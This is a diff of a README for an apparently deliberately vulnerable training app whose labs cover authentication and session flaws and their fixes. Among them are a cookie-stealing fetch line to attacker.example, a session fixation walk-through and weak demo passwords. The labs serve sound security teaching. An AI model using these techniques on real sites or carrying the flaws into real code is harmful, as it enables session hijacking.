@@ -46,7 +46,6 @@ Each lab is self-contained (~10–15 min). You can do them in order or jump arou
 ### Install & run
 
 ```bash
-cd app
 pnpm install
 cp .env.example .env
 pnpm prisma migrate dev --name init
@@ -60,16 +59,16 @@ You should see a red banner: **INTENTIONALLY VULNERABLE APP — DO NOT DEPLOY**.
 
 ### Demo accounts
 
-| Username | Password   | Role  |
-|----------|------------|-------|
-| admin    | admin123   | admin |
-| alice    | password   | user  |
-| bob      | letmein    | user  |
-| charlie  | qwerty     | user  |
-| dave     | 123456     | user  |
-| eve      | iloveyou   | user  |
-| frank    | monkey     | user  |
-| grace    | dragon     | user  |
+| Username | Password | Role  |
+| -------- | -------- | ----- |
+| admin    | admin123 | admin |
+| alice    | password | user  |
+| bob      | letmein  | user  |
+| charlie  | qwerty   | user  |
+| dave     | 123456   | user  |
+| eve      | iloveyou | user  |
+| frank    | monkey   | user  |
+| grace    | dragon   | user  |
 
 ### Resetting between labs
 
@@ -187,7 +186,7 @@ Minimal in-memory limiter (good enough for the lab):
 const tries = new Map<string, number[]>();
 function rateLimit(key: string, max = 5, windowMs = 60_000) {
   const now = Date.now();
-  const arr = (tries.get(key) ?? []).filter(t => now - t < windowMs);
+  const arr = (tries.get(key) ?? []).filter((t) => now - t < windowMs);
   arr.push(now);
   tries.set(key, arr);
   return arr.length > max;
@@ -208,7 +207,7 @@ After ~5 attempts you should see HTTP 429 errors and the script should fail to f
 
 ## Lab 3 — Predictable session IDs
 
-> **Vulnerability**: Session ID = `base64(userId + "." + Date.now())`. Knowing approximately *when* a user logged in plus their userId, you can brute-force the session id in milliseconds.
+> **Vulnerability**: Session ID = `base64(userId + "." + Date.now())`. Knowing approximately _when_ a user logged in plus their userId, you can brute-force the session id in milliseconds.
 
 ### Theory
 
@@ -258,7 +257,7 @@ Re-run the hijack script after patching. It should time out without a hit. ✅
 
 ## Lab 4 — Session ID exposed in URL
 
-> **Vulnerability**: `/api/me` accepts `?sid=...` as an alternative to the cookie. Session ids in URLs end up in browser history, server logs, the `Referer` header sent to *every* third-party (Google Analytics, ad networks, fonts), and shared screenshots.
+> **Vulnerability**: `/api/me` accepts `?sid=...` as an alternative to the cookie. Session ids in URLs end up in browser history, server logs, the `Referer` header sent to _every_ third-party (Google Analytics, ad networks, fonts), and shared screenshots.
 
 ### Theory
 
@@ -306,13 +305,13 @@ Three flags every session cookie needs:
 2. Open DevTools console. Type:
 
 ```js
-document.cookie
+document.cookie;
 ```
 
 You see something like `"sid=Mi4xNzMx..."`. A real XSS bug anywhere on the site could exfiltrate this in one line:
 
 ```js
-fetch("https://attacker.example/?c=" + document.cookie)
+fetch("https://attacker.example/?c=" + document.cookie);
 ```
 
 3. Inspect the cookie in DevTools → Application → Cookies. Note: `HttpOnly` column = unchecked. `Secure` = unchecked. `SameSite` = empty.
@@ -341,7 +340,7 @@ After patching, run `document.cookie` in DevTools — `sid` should NOT appear. T
 
 ## Lab 6 — Username enumeration
 
-> **Vulnerability**: `/api/login` returns *different* error messages for "user does not exist" vs "wrong password". Attackers can confirm which usernames are valid before running a credential-stuffing attack — saving them effort and improving hit rate.
+> **Vulnerability**: `/api/login` returns _different_ error messages for "user does not exist" vs "wrong password". Attackers can confirm which usernames are valid before running a credential-stuffing attack — saving them effort and improving hit rate.
 
 ### Theory
 
@@ -406,14 +405,14 @@ Both invalid-username and wrong-password requests return identical JSON and iden
 Two related bugs:
 
 - **No expiry**: long-lived sessions multiply leak impact. Use sliding (idle) and absolute expiry.
-- **Session fixation**: if the server doesn't issue a *new* session id on login, an attacker who pre-set a known sid in the victim's browser (via a phishing link) is now logged in *as the victim*.
+- **Session fixation**: if the server doesn't issue a _new_ session id on login, an attacker who pre-set a known sid in the victim's browser (via a phishing link) is now logged in _as the victim_.
 
 ### Exploit (session fixation walk-through)
 
 1. As an attacker, set a sid in your own browser by visiting:
    `http://localhost:3000/dashboard?sid=Zml4ZWQtYnktYXR0YWNrZXI=` (decodes to "fixed-by-attacker", but any value works once we add it to `Session` table).
 
-   Easier reproduction: log alice in to capture a real id, then *don't log out*. Even after she clicks logout, a captured cookie may still be reusable depending on cleanup.
+   Easier reproduction: log alice in to capture a real id, then _don't log out_. Even after she clicks logout, a captured cookie may still be reusable depending on cleanup.
 
 2. Demonstrate longevity:
 
@@ -489,7 +488,10 @@ if (password.length < 12) {
 }
 const blocklist = new Set(["password", "qwerty", "letmein" /*...*/]);
 if (blocklist.has(password.toLowerCase())) {
-  return NextResponse.json({ error: "password is too common" }, { status: 400 });
+  return NextResponse.json(
+    { error: "password is too common" },
+    { status: 400 },
+  );
 }
 ```
 
@@ -593,7 +595,8 @@ Dependencies (`speakeasy` and `qrcode`) are already in `package.json`.
        token: body.totp,
        window: 1, // tolerate ±30s clock drift
      });
-     if (!ok) return NextResponse.json({ error: "invalid 2fa" }, { status: 401 });
+     if (!ok)
+       return NextResponse.json({ error: "invalid 2fa" }, { status: 401 });
    }
    ```
 
